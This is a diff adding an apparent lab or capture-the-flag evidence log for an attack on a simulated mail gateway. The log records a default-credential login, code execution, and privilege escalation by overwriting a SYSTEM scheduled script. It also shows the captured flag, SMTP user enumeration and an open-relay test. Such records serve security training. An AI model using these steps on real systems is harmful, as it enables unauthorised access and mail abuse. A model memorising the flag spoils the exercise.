@@ -1,0 +1,27 @@
+﻿=== Anqiong Mail Lab exploit evidence ===
+time: 2026-11-18T16:42:14
+login form: True
+weak login admin/admin: True
+rce identity: desktop-uecrfg1\mailgw
+root flag before escalation: ERROR: export failed: open C:\ProgramData\AnqiongLab\root\flag.txt: Access is denied.
+config contains sync task: True
+config contains bind password: True
+maintenance script overwritten: True
+modified sync.cmd:
+@echo off 
+copy /Y C:\ProgramData\AnqiongLab\root\flag.txt C:\ProgramData\AnqiongLab\public\flag.txt 
+
+waiting for SYSTEM task (max 90s)...
+root flag after escalation: FLAG{ZHONGCAI_MAIL_GATEWAY_SYSTEM_7c1e9b42}
+flag format valid: True
+task last run: 11/18/2026 16:43:01 result=0
+public flag ACL: C:\ProgramData\AnqiongLab\public\flag.txt DESKTOP-UECRFG1\mailgw:(I)(M)                                           NT AUTHORITY\SYSTEM:(I)(F)                                           BUILTIN\Administrators:(I)(F)                                           BUILTIN\Users:(I)(RX)  Successfully processed 1 files; Failed processing 0 files
+
+platform project: 03fb4e476804224c (Zhongcai Mail Lab local)
+platform task: e07afe1758f1ca1b (Mail Gateway Full Chain)
+platform result: 263 assets, 5 findings (high 3 / medium 1 / low 1)
+platform findings: weak_form_login, path_traversal, js_secret, sensitive_files, security_headers
+smtp: 220 mail.zhongcai.lab ESMTP ZhongcaiMail 1.4.2
+smtp vrfy: admin@zhongcai.lab, finance@zhongcai.lab, it@zhongcai.lab
+smtp relay: RCPT TO:<victim@example.com> -> 250 2.1.5 Ok (external domain accepted)
+
